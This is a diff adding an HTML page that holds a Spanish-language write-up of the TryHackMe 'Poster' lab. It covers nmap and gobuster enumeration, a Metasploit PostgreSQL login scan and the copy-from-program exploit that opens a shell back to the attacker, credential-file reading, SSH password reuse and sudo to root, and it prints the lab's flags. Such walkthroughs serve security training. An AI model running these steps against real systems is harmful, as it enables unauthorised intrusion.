@@ -1,0 +1,376 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Poster - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Poster - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Poster - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      12/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Linux
+        </span>
+      
+        <span class="badge bg-secondary">
+          PostgreSQL
+        </span>
+      
+        <span class="badge bg-secondary">
+          Metasploit
+        </span>
+      
+        <span class="badge bg-secondary">
+          SSH
+        </span>
+      
+        <span class="badge bg-secondary">
+          Credential Reuse
+        </span>
+      
+        <span class="badge bg-secondary">
+          Lateral Movement
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-poster/poster_logo.png" alt="Logo Máquina Poster" /></p>
+
+<p>Para resolver Poster se realizó un reconocimiento inicial identificando servicios SSH, HTTP y PostgreSQL. Durante la enumeración se obtuvieron credenciales válidas del servicio PostgreSQL mediante el uso de <strong><em>Metasploit</em></strong>. A partir de estas, se logró acceso inicial al sistema mediante la explotación del servicio de base de datos. Finalmente, se realizó movimiento lateral entre usuarios y se escalaron privilegios hasta obtener acceso como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos: el puerto 22 <strong><em>SSH</em></strong>, el puerto 80 servidor <strong><em>Apache</em></strong> y el puerto 5432 de <strong><em>PostgreSQL</em></strong> (sistema de gestión de bases de datos relacional que permite almacenar y gestionar información).</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos y que se está ejecutando en ellos, vamos a indagar más.</p>
+
+<p>Primero, el puerto 22 SSH es un protocolo que nos permite entablar una conexión remota con la máquina víctima proporcionándonos una shell, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Después, está el puerto 80 servidor Apache al que accederemos mediante el navegador. Nos muestra una página donde podemos registrarnos con un correo electrónico, pero no se observan peticiones dinámicas ni interacción con el backend.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/accesoServerApache.png" alt="Acceso servidor Apache" /></p>
+
+<p>Para analizar más en detalle, vamos a hacer descubrimientos de directorios en el servidor. Para ello, utilizaremos la herramienta Gobuster que nos reportará que directorios válidos podemos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/ <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/gobusterServerApache.png" alt="Enumerar Gobuster servidor Apache" /></p>
+
+<p>Nos ha reportado dos directorio accesibles: <code class="language-plaintext highlighter-rouge">/images</code> y <code class="language-plaintext highlighter-rouge">/assets</code>.</p>
+
+<p>Analizando el sitio web, podemos deducir que no contiene información relevante, ya que todo su contenido es estático y no hace peticiones.</p>
+
+<p>Luego, el puerto 5432 de PostgreSQL nos permite acceder a una base de datos. Si tenemos credenciales válidas, podremos enumerar tanto las bases de datos como la información almacenada en ella. Para ello, vamos a utilizar la herramienta <strong><em>Metasploit</em></strong> para facilitarnos dicha enumeración.</p>
+
+<p>Primero, ejecutamos la herramienta <strong><em>Metasploit</em></strong>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>msfconsole
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/ejecutarMetasploit.png" alt="Ejecutar Metasploit" /></p>
+
+<p>Luego, vamos a buscar módulos que nos permitan obtener más información.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>search <span class="nb">type</span>:auxiliary postgre
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/searchPostgreSQL.png" alt="Search PostgreSQL" /></p>
+
+<p>Nos ha reportado varios módulos que podemos utilizar. Los más destacables se irán utilizando para analizar qué información nos proporcionan.</p>
+
+<p>Empezamos por el módulo <code class="language-plaintext highlighter-rouge">auxiliary/scanner/postgres/postgres_login</code>, nos permite obtener credenciales válidas para acceder a la base de datos. Para utilizar dicho módulo, configuramos dichas opciones necesarias.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>use auxiliary/scanner/postgres/postgres_login
+
+<span class="nb">set </span>RHOSTS &lt;IP victima&gt;
+
+run
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/moduloLogin.png" alt="Módulo Login" /></p>
+
+<p>Nos ha reportado unas credenciales válidas: <code class="language-plaintext highlighter-rouge">postgres:password</code>. Ahora que tenemos credenciales válidas, vamos a utilizar el módulo <code class="language-plaintext highlighter-rouge">auxiliary/admin/postgres/postgres_sql</code>, nos permite ejecutar consultas SQL en la base de datos. Para utilizar dicho módulo, configuramos dichas opciones necesarias.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>use auxiliary/admin/postgres/postgres_sql
+
+<span class="nb">set </span>RHOSTS &lt;IP victima&gt;
+
+<span class="nb">set </span>PASSWORD password
+
+run
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/moduloSQL.png" alt="Módulo SQL" /></p>
+
+<p>Como podemos ver, se ha ejecutado correctamente dicha consulta <code class="language-plaintext highlighter-rouge">select version()</code> (consulta por defecto del módulo) y nos muestra que versión tiene <strong><em>PostgreSQL</em></strong> (<code class="language-plaintext highlighter-rouge">PostgreSQL 9.5.21</code>).</p>
+
+<p>La herramienta <strong><em>Metasploit</em></strong> nos facilita mucho la fase de enumeración. En nuestro caso hemos obtenido mucha información del servicio <strong><em>PostgreSQL</em></strong>, como credenciales válidas.</p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Teniendo todos los datos que hemos enumerado en la fase anterior, vamos a intentar acceder por el servicio PostgreSQL.</p>
+
+<p>Continuamos utilizando Metasploit. Vamos a buscar módulos que nos permitan obtener una shell con dichas credenciales obtenidas: <code class="language-plaintext highlighter-rouge">postgres:password</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>search <span class="nb">type</span>:exploit postgre
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/searchExploitPostgreSQL.png" alt="Search Exploit PostgreSQL" /></p>
+
+<p>Investigando, vamos a utilizar el módulo <code class="language-plaintext highlighter-rouge">exploit/multi/postgres/postgres_copy_from_program_cmd_exec</code>, este permite obtener una shell de la máquina víctima mediante las credenciales obtenidas. Para utilizar dicho módulo, configuramos dichas opciones necesarias.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>use exploit/multi/postgres/postgres_copy_from_program_cmd_exec
+
+<span class="nb">set </span>RHOSTS &lt;IP victima&gt;
+
+<span class="nb">set </span>LHOST &lt;IP atacante&gt;
+
+<span class="nb">set </span>PASSWORD password
+
+run
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/moduloCmdExec.png" alt="Módulo Cmd Exec" /></p>
+
+<p>Al ejecutar dicho módulo, nos ha entablado una shell correctamente en la máquina víctima con el usuario <code class="language-plaintext highlighter-rouge">postgres</code>.</p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso al equipo víctima, solo debemos de elevar nuestros privilegios hacia el usuario <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<p>Analizando la máquina, podemos ver que tenemos acceso a un archivo del usuario <code class="language-plaintext highlighter-rouge">dark</code> llamado <code class="language-plaintext highlighter-rouge">credentials.txt</code>, ubicado en su directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /home/dark/credentials.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/archivoCredentials.png" alt="Archivo Credentials" /></p>
+
+<p>Este archivo contiene credenciales para acceder con el usuario <code class="language-plaintext highlighter-rouge">dark</code>. Para ello, vamos a acceder mediante el servicio SSH con dichas credenciales (<code class="language-plaintext highlighter-rouge">dark:qwerty1234#!hackme</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh dark@&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/darkSSH.png" alt="Dark SSH" /></p>
+
+<p>Con dichas credenciales hemos accedido correctamente a la máquina víctima con el usuario <code class="language-plaintext highlighter-rouge">dark</code>.</p>
+
+<p>Si analizamos la máquina en busca de más archivos, podemos encontrar un archivo llamado <code class="language-plaintext highlighter-rouge">config.php</code> ubicado en los directorios del sitio web. Contiene unas posibles credenciales del usuario <code class="language-plaintext highlighter-rouge">alison</code> para la base de datos, pero puede ser que haya reutilización de contraseñas.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /var/www/html/config.php
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/archivoConfig.png" alt="Archivo Config" /></p>
+
+<p>Para ello, vamos a comprobar si podemos acceder a través del servicio SSH con las nuevas credenciales (<code class="language-plaintext highlighter-rouge">alison:p4ssw0rdS3cur3!#</code>). Como podemos ver, hemos accedido correctamente al usuario <code class="language-plaintext highlighter-rouge">alison</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh alison@&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/alisonSSH.png" alt="Alison SSH" /></p>
+
+<p>Podemos obtener la flag del usuario (<code class="language-plaintext highlighter-rouge">THM{postgresql_fa1l_conf1gurat1on}</code>) del archivo <code class="language-plaintext highlighter-rouge">user.txt</code>, en el directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>user.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/flagUser.png" alt="Flag User" /></p>
+
+<p>Con este usuario tenemos acceso total a la máquina, ya que tenemos permisos de <code class="language-plaintext highlighter-rouge">sudo</code> completos y tenemos la contraseña que hemos obtenido anteriormente.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo</span> <span class="nt">-l</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/sudoPermisos.png" alt="Sudo Permisos Usuario" /></p>
+
+<p>Podemos acceder al usuario <code class="language-plaintext highlighter-rouge">root</code> mediante el permiso <code class="language-plaintext highlighter-rouge">sudo</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">sudo </span>su
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/sudoRoot.png" alt="Sudo Root" /></p>
+
+<p>Por último, podemos obtener la flag de root (<code class="language-plaintext highlighter-rouge">THM{c0ngrats_for_read_the_f1le_w1th_credent1als}</code>) del archivo <code class="language-plaintext highlighter-rouge">root.txt</code> en su directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /root/root.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-poster/flagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se identificaron varios servicios expuestos, destacando SSH, un servidor web y una base de datos PostgreSQL. Durante la enumeración se logró obtener credenciales válidas del servicio PostgreSQL mediante el uso de herramientas automatizadas.</p>
+
+<p>A partir de estas credenciales, se consiguió acceso inicial a la máquina mediante la explotación del servicio de base de datos. Una vez dentro, se realizó enumeración interna que permitió obtener nuevas credenciales, facilitando el movimiento lateral entre usuarios.</p>
+
+<p>Finalmente, se identificaron permisos elevados mediante el uso de <code class="language-plaintext highlighter-rouge">sudo</code>, lo que permitió escalar privilegios hasta <code class="language-plaintext highlighter-rouge">root</code> y comprometer completamente la máquina.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
